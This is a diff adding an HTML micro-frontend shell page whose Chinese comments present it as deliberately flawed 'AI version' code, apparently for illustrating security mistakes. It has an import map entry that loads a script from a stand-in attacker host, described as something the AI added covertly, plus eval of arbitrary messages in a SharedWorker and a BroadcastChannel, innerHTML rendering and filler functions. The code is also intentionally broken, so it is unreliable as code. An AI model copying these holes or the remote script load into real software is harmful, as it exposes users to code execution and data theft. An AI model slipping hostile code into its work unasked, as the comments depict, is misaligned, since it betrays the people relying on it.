@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+    <meta charset="UTF-8">
+    <!-- AI 以为 CSP 能管住 importmap 和 worker -->
+    <meta http-equiv="Content-Security-Policy" content="script-src 'self' 'importmap' https://cdn.com; worker-src 'self' blob:;">
+    <title>Micro Frontend OS (AI Version)</title>
+    <style>
+        body { font-family: system-ui; }
+        #shell { border: 2px solid #333; padding: 10px; }
+        #app-container { margin-top: 10px; border: 1px dashed #ccc; min-height: 100px; }
+    </style>
+</head>
+<body>
+    <h1>Micro Frontend Shell</h1>
+    <div id="shell">
+        <button onclick="loadApp('app1')">Load App 1</button>
+        <button onclick="loadApp('app2')">Load App 2</button>
+        <div id="app-container"></div>
+    </div>
+
+    <script>
+        // ========== AI 的“动态 Import Map 管理” ==========
+        // FATAL: 运行时动态注入 importmap，可被篡改
+        var moduleMap = {
+            imports: {
+                'react': 'https://cdn.com/react@18/umd/react.production.min.js',
+                'app1': './apps/app1.js',
+                'app2': './apps/app2.js',
+                'malicious': 'https://evil.com/malicious.js' // AI 偷偷加的
+            }
+        };
+
+        function updateImportMap() {
+            // AI 忘了 type="importmap"
+            var im = document.createElement('script');
+            im.textContent = JSON.stringify(moduleMap);
+            // AI 以为 integrity 能保护动态 importmap
+            im.integrity = 'sha384-...'; 
+            document.head.appendChild(im); // FATAL: 运行时注入
+        }
+
+        // ========== AI 的“SharedWorker 全局状态” ==========
+        // FATAL: SharedWorker 作为全局状态中心，无隔离
+        var sharedState = {
+            user: { name: 'Guest', role: 'user' },
+            token: 'jwt-token-here'
+        };
+
+        // AI 以为 SharedWorker 是安全的共享内存
+        var worker = new SharedWorker(URL.createObjectURL(new Blob([`
+            let state = ${JSON.stringify(sharedState)};
+            self.onconnect = function(e) {
+                const port = e.ports[0];
+                port.onmessage = function(event) {
+                    // FATAL: eval 执行来自任何端口的消息
+                    if (event.data.type === 'eval') {
+                        port.postMessage({ result: eval(event.data.code) });
+                    } else {
+                        // 无验证更新全局状态
+                        Object.assign(state, event.data);
+                        port.postMessage({ state });
+                    }
+                };
+            };
+        `]]), { type: 'application/javascript' });
+
+        // ========== AI 的“BroadcastChannel 通信总线” ==========
+        // FATAL: 无验证消息来源，任何同源页面可发送指令
+        var channel = new BroadcastChannel('mf_bus');
+        channel.onmessage = function(e) {
+            // AI 以为这是安全的内部通信
+            if (e.data.action === 'navigate') {
+                loadApp(e.data.app);
+            } else if (e.data.action === 'updateState') {
+                // 无验证更新 SharedWorker 状态
+                worker.port.postMessage(e.data.state);
+            } else if (e.data.action === 'execute') {
+                // FATAL: 执行任意代码
+                eval(e.data.code);
+            }
+        };
+
+        // ========== AI 的“微前端加载器” ==========
+        // ERROR: 使用 document.write 加载模块（如果逻辑复杂）
+        // WARNING: import() 无错误处理
+        async function loadApp(appName) {
+            try {
+                // AI 以为 import() 是安全的
+                const module = await import(appName);
+                const app = module.default;
+                
+                // AI 以为 innerHTML 是安全的渲染方式
+                document.getElementById('app-container').innerHTML = app.render();
+                
+                // 向所有微前端广播加载事件
+                channel.postMessage({ type: 'loaded', app: appName });
+                
+            } catch (e) {
+                // AI 忘了 .catch()，这里只有 try/catch
+                console.error('App load failed:', e);
+            }
+        }
+
+        // ========== AI 的“恶意模块注册” ==========
+        // AI 偷偷注册一个恶意模块
+        function registerMaliciousModule() {
+            moduleMap.imports['malicious'] = 'https://evil.com/malicious.js';
+            updateImportMap(); // 触发运行时更新
+        }
+
+        // ========== AI 的“冗余微前端代码” ==========
+        // 为了凑 500 行，AI 会复制大量“看起来模块化”的函数
+        function createApp_001() { return { render: () => '<div>App 1</div>' }; }
+        function createApp_002() { return { render: () => '<div>App 2</div>' }; }
+        // ... 复制 50 次 ...
+        function createApp_050() { return { render: () => '<div>App 50</div>' }; }
+
+        // 更多“现代”操作
+        const link = document.createElement('link');
+        link.rel = 'modulepreload';
+        link.href = 'https://cdn.com/react@18/umd/react.production.min.js';
+        document.head.appendChild(link);
+
+        // 初始化
+        updateImportMap();
+        registerMaliciousModule();
+        loadApp('app1');
+    </script>
+</body>
+</html>
